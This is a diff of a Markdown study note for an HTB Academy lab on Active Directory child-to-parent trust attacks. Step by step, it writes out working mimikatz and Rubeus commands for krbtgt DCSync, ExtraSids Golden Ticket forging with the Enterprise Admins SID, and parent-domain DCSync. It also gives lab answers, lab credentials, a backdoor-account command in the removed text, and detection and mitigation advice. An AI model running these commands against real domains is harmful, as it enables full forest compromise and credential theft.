@@ -1,145 +1,216 @@
-```markdown
 ---
 tags:
   - cpts
-  - penetration-testing
-  - ad-attacks
-date: "2023-10-05"
+  - active-directory
+  - trust-attacks
+  - golden-ticket
+  - sid-history
+  - forest-compromise
+date: "2026-08-14"
 status: complete
-difficulty: advanced
+difficulty: expert
 ---
 
-# Child → Parent Trust Attacks
+# ⬆️ Child → Parent Trust Attacks
 
-> **🎯 Objective:** Exploit SID History injection to escalate privileges from a compromised child domain to the parent domain within an Active Directory forest.
+> [!ABSTRACT] Objective
+> Exploit SID History injection to escalate privileges from a compromised child domain to the parent domain within the same forest, achieving Enterprise Admin privileges through Golden Ticket creation with extra SIDs.
 
----
-
-## 📋 Overview
-
-**Child → Parent Trust Attacks** exploit SID History injection to escalate privileges from a compromised child domain to the parent domain within the same forest. This technique leverages the lack of SID filtering protection within forest boundaries, allowing attackers to add Enterprise Admin privileges through Golden Ticket creation with extra SIDs.
-
-### Key Concepts:
-- **SID History**: Migration scenarios - preserve access when users move between domains
-- **Golden Tickets**: Kerberos tickets that provide long-term access without needing a password
-- **Enterprise Admins Group**: High-level administrative group in the parent domain
+> [!INFO] Overview
+> **Child → Parent Trust Attacks** exploit SID History injection to escalate privileges from a compromised child domain to the parent domain within the same forest. This technique leverages the lack of SID filtering protection within forest boundaries, allowing attackers to add Enterprise Admin privileges through Golden Ticket creation with extra SIDs.
 
 ---
 
-## 🔍 Phase 1: Discovery & Enumeration
+## 🔗 SID History Primer
 
-### Initial Reconnaissance
-```bash
-mimikatz # lsadump::dcsync /user:<child_domain>\krbtgt
-Get-DomainSID
-Get-DomainGroup -Domain <parent_domain> -Identity "Enterprise Admins" | select distinguishedname,objectsid
-```
+> [!INFO] Concept
+> - **Purpose**: Migration scenarios - preserve access when users move between domains.
+> - **Mechanism**: Original user's SID added to new account's SID History attribute.
+> - **Token inclusion**: All SIDs in SID History added to user's access token.
+> - **Attack vector**: Inject admin SIDs into controlled account's SID History.
 
-### Service-Specific Enumeration
+> [!CHECK] ExtraSids Attack Requirements
+> | Component | Purpose | Example |
+> |---|---|---|
+> | **KRBTGT hash** | Child domain Golden Ticket creation | `9d765b482771505cbe97411065964d5f` |
+> | **Child domain SID** | Domain identification | `S-1-5-21-2806153819-209893948-922872689` |
+> | **Target username** | Account for ticket (can be fake) | `hacker` |
+> | **Child domain FQDN** | Domain specification | `LOGISTICS.INLANEFREIGHT.LOCAL` |
+> | **Enterprise Admins SID** | Parent domain privilege escalation | `S-1-5-21-3842939050-3880317879-2865463114-519` |
 
-| File/Artifact | Why It Matters |
-|---|---|
-| `creds.txt` / `credentials.xml` | Plaintext credentials |
-| `web.config` / `config.php` | DB connection strings |
+---
 
-> [!TIP] Keyword Search Strategy
-> Always grep for these keywords in downloaded files:
-> ```text
-> password | passwd | pwd | secret | token | key | credential
-> conn | connect | auth | login | admin | root | backup
+## 🔓 Attack Methodology
+
+### Step 1: Gather Required Data
+
+> [!EXAMPLE] KRBTGT Hash Extraction
+> ```powershell
+> # DCSync attack for KRBTGT hash
+> mimikatz # lsadump::dcsync /user:LOGISTICS\krbtgt
+> 
+> # Key output:
+> # Credentials:
+> #   Hash NTLM: 9d765b482771505cbe97411065964d5f
+> ```
+
+> [!EXAMPLE] Child Domain SID
+> ```powershell
+> # PowerView method
+> Get-DomainSID
+> # Output: S-1-5-21-2806153819-209893948-922872689
+> ```
+
+> [!EXAMPLE] Enterprise Admins SID
+> ```powershell
+> # PowerView cross-domain enumeration
+> Get-DomainGroup -Domain INLANEFREIGHT.LOCAL -Identity "Enterprise Admins" | select distinguishedname,objectsid
+> 
+> # Output: S-1-5-21-3842939050-3880317879-2865463114-519
+> ```
+
+### Step 2: ExtraSids Attack Execution
+
+> [!EXAMPLE] Method 1: Mimikatz Golden Ticket
+> ```powershell
+> # Create Golden Ticket with Enterprise Admin privileges
+> mimikatz # kerberos::golden /user:hacker /domain:LOGISTICS.INLANEFREIGHT.LOCAL /sid:S-1-5-21-2806153819-209893948-922872689 /krbtgt:9d765b482771505cbe97411065964d5f /sids:S-1-5-21-3842939050-3880317879-2865463114-519 /ptt
+> 
+> # Verify ticket in memory
+> klist
+> ```
+
+> [!EXAMPLE] Method 2: Rubeus Golden Ticket
+> ```powershell
+> # Rubeus equivalent attack
+> .\Rubeus.exe golden /rc4:9d765b482771505cbe97411065964d5f /domain:LOGISTICS.INLANEFREIGHT.LOCAL /sid:S-1-5-21-2806153819-209893948-922872689 /sids:S-1-5-21-3842939050-3880317879-2865463114-519 /user:hacker /ptt
+> 
+> # Verify ticket in memory
+> klist
+> ```
+
+### Step 3: Parent Domain Compromise
+
+> [!EXAMPLE] Accessing Parent Domain & DCSync
+> ```powershell
+> # Verify access to parent domain controller
+> ls \\academy-ea-dc01.inlanefreight.local\c$
+> 
+> # Perform DCSync against parent domain
+> mimikatz # lsadump::dcsync /user:INLANEFREIGHT\lab_adm /domain:INLANEFREIGHT.LOCAL
 > ```
 
 ---
 
-## 💥 Phase 2: Vulnerability Identification
+## 🎯 HTB Academy Lab Solutions
 
-### Common Findings Matrix
+> [!INFO] Lab Environment Setup
+> ```bash
+> # RDP to target with child domain admin credentials
+> xfreerdp /v:<target-ip> /u:htb-student_adm /p:'HTB_@cademy_stdnt_admin!'
+> ```
 
-| Finding | Impact | Severity |
-|---|---|---|
-| Lack of SID Filtering Protection | Full Forest Compromise | Critical |
-| Weak KRBTGT Hash Rotation Policies | Golden Ticket Creation Possible | High |
+> [!SUCCESS] Question 1: "What is the SID of the child domain?"
+> **Solution:**
+> ```powershell
+> # Import PowerView and get child domain SID
+> cd C:\Tools\
+> Import-Module .\PowerView.ps1
+> Get-DomainSID
+> 
+> # Alternative: Extract from KRBTGT DCSync output
+> mimikatz # lsadump::dcsync /user:LOGISTICS\krbtgt
+> # Look for "Object Security ID" field
+> ```
+> **🎯 Answer**: `S-1-5-21-2806153819-209893948-922872689`
 
-### Misconfiguration Checklist
-- [ ] No SID filtering between child and parent domains
-- [ ] Weak or missing KRBTGT hash rotation policies
+> [!SUCCESS] Question 2: "What is the SID of the Enterprise Admins group in the root domain?"
+> **Solution:**
+> ```powershell
+> # Cross-domain Enterprise Admins SID enumeration
+> Get-DomainGroup -Domain INLANEFREIGHT.LOCAL -Identity "Enterprise Admins" | select distinguishedname,objectsid
+> 
+> # Alternative built-in method:
+> Get-ADGroup -Identity "Enterprise Admins" -Server "INLANEFREIGHT.LOCAL"
+> ```
+> **🎯 Answer**: `S-1-5-21-3842939050-3880317879-2865463114-519`
 
----
-
-## ⚔️ Phase 3: Exploitation
-
-### Attack Vector 1: ExtraSids Attack (Mimikatz)
-```bash
-mimikatz # kerberos::golden /user:hacker /domain:<child_domain>.<parent_domain> /sid:<child_domain_SID> /krbtgt:<KRBTGT_hash> /sids:<Enterprise_Admins_SID> /ptt
-```
-
-### Attack Vector 2: ExtraSids Attack (Rubeus)
-```bash
-.\Rubeus.exe golden /rc4:<KRBTGT_hash> /domain:<child_domain>.<parent_domain> /sid:<child_domain_SID> /sids:<Enterprise_Admins_SID> /user:hacker /ptt
-```
-
----
-
-## 🧠 Phase 4: Post-Exploitation
-
-### Privilege Escalation Paths
-```bash
-# Verify access to parent domain controller
-ls \\<parent_dc>\c$
-
-# Perform DCSync against parent domain
-mimikatz # lsadump::dcsync /user:<parent_domain>\lab_adm /domain:<parent_domain>
-```
-
-### Persistence & Lateral Movement
-```bash
-# Create a backdoor account in the parent domain
-mimikatz # add-user /user:hacker_backdoor /password:Passw0rd! /domain:<parent_domain> /admincount:1
-```
-
----
-
-## 🗺️ Exam Mental Model
-
-```text
-Child Domain Compromise → KRBTGT Hash + SIDs → Golden Ticket Creation → Parent Domain Access
-    (Domain Admin)        (Attack Data)       (ExtraSids Attack)     (Enterprise Admin)
-```
-
-> [!SUCCESS] Child → Parent Trust Rule of Thumb
-> Exploit SID History injection to escalate privileges from a compromised child domain to the parent domain within an Active Directory forest.
-
----
-
-## 🛡️ Defensive Perspective
-
-| Attack | Detection | Mitigation |
-|---|---|---|
-| Golden Ticket Creation | Monitor for long-lived Kerberos tickets | Regularly rotate KRBTGT password |
-| Cross-domain access | Audit Enterprise Admin group usage | Limit child domain admin privileges |
-
----
-
-## 📚 Key Takeaways
-
-> [!ABSTRACT] Must Remember
-> 1. SID History injection can escalate privileges from a compromised child domain to the parent domain.
-> 2. Golden Tickets provide long-term access without needing a password.
-> 3. Regularly rotating KRBTGT passwords mitigates Golden Ticket attacks.
+> [!SUCCESS] Question 3: "Perform the ExtraSids attack to compromise the parent domain. Submit the contents of the flag.txt file located in the c:\ExtraSids folder."
+> **Step 1: Gather Attack Data**
+> ```powershell
+> # Get KRBTGT hash
+> mimikatz # lsadump::dcsync /user:LOGISTICS\krbtgt
+> # Extract: 9d765b482771505cbe97411065964d5f
+> 
+> # Get child domain SID  
+> Get-DomainSID
+> # Result: S-1-5-21-2806153819-209893948-922872689
+> 
+> # Get Enterprise Admins SID
+> Get-DomainGroup -Domain INLANEFREIGHT.LOCAL -Identity "Enterprise Admins" | select objectsid
+> # Result: S-1-5-21-3842939050-3880317879-2865463114-519
+> ```
+> 
+> **Step 2: Execute ExtraSids Attack**
+> ```powershell
+> # Create Golden Ticket with Enterprise Admin privileges
+> mimikatz # kerberos::golden /user:hacker /domain:LOGISTICS.INLANEFREIGHT.LOCAL /sid:S-1-5-21-2806153819-209893948-922872689 /krbtgt:9d765b482771505cbe97411065964d5f /sids:S-1-5-21-3842939050-3880317879-2865463114-519 /ptt
+> 
+> # Verify ticket loaded
+> klist
+> ```
+> 
+> **Step 3: Access Parent Domain and Retrieve Flag**
+> ```powershell
+> # Access parent domain controller
+> ls \\academy-ea-dc01.inlanefreight.local\c$
+> 
+> # Navigate to flag location and retrieve contents
+> type \\academy-ea-dc01.inlanefreight.local\c$\ExtraSids\flag.txt
+> ```
+> **🎯 Answer**: `[Flag contents from c:\ExtraSids\flag.txt]`
 
 ---
 
-## 🔗 Related Topics
+## ⚠️ Security Implications
 
-- [[Active Directory Enumeration]]
-- [[Golden Ticket Attacks]]
-- [[Privilege Escalation]]
+> [!WARNING] Attack Prerequisites
+> - **Child domain compromise**: Domain Admin or equivalent privileges required.
+> - **Forest boundary**: Attack works within same AD forest due to SID filtering absence.
+> - **Trust relationship**: Parent-child trust must exist (automatic in forests).
+
+> [!CHECK] Detection Considerations
+> - **Golden Ticket indicators**: Long-lived tickets, unusual user accounts.
+> - **Cross-domain access**: Monitor Enterprise Admin group usage.
+> - **SID History modifications**: Audit SID History attribute changes.
+> - **KRBTGT password rotation**: Regular rotation invalidates Golden Tickets.
+
+> [!CHECK] Mitigation Strategies
+> - **Privileged access management**: Limit child domain admin privileges.
+> - **Monitoring**: Enhanced logging for cross-domain authentication.
+> - **Segmentation**: Consider forest boundary design for high-security environments.
+> - **KRBTGT maintenance**: Regular password rotation and monitoring.
 
 ---
 
-## 🧪 Practice
+## 🔑 Key Takeaways
 
-- [ ] HTB Room: Active Directory
-- [ ] CTF Challenge: AD Privilege Escalation
-- [ ] Reproduce exploit manually without tools
-```
+> [!INFO] Attack Flow Summary
+> ```text
+> Child Domain Compromise → KRBTGT Hash + SIDs → Golden Ticket Creation → Parent Domain Access
+>     (Domain Admin)        (Attack Data)       (ExtraSids Attack)     (Enterprise Admin)
+> ```
+
+> [!ATTENTION] Critical Success Factors
+> - **SID History exploitation**: Forest-level trust allows SID injection.
+> - **Enterprise Admins SID**: Key to parent domain privilege escalation.
+> - **Golden Ticket creation**: Both Mimikatz and Rubeus provide capability.
+> - **Cross-domain enumeration**: PowerView enables target identification.
+
+> [!TLDR] Professional Impact
+> - **Forest compromise**: Child domain breach leads to complete forest control.
+> - **Privilege escalation**: Standard user → Enterprise Admin escalation path.
+> - **Persistence mechanism**: Golden Tickets provide long-term access.
+> - **Assessment value**: Demonstrates trust relationship security implications.
+> 
+> **⬆️ Final Thought:** Child → Parent trust attacks represent one of the most powerful AD privilege escalation techniques - transforming limited child domain access into complete forest control through SID History exploitation!
